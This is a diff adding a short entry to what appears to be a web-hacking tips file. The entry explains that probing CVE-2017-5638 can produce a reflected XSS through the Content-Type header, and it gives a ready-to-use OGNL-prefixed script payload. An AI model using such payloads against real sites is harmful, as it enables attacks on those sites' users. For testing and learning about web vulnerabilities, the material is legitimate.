@@ -1,3 +1,9 @@
+## Message displayed when attempting CVE-2017-5638
+You can get a reflected XSS via the content-type request header if you inject:
+```
+Content-Type: %{(#_='multipart/form-data')}<script>alert(document.domain)</script>
+```
+
 ## Linux filenames and uploads
 This has been a trick I have used for years. When I am lazy, I find my trusty file
 ```html
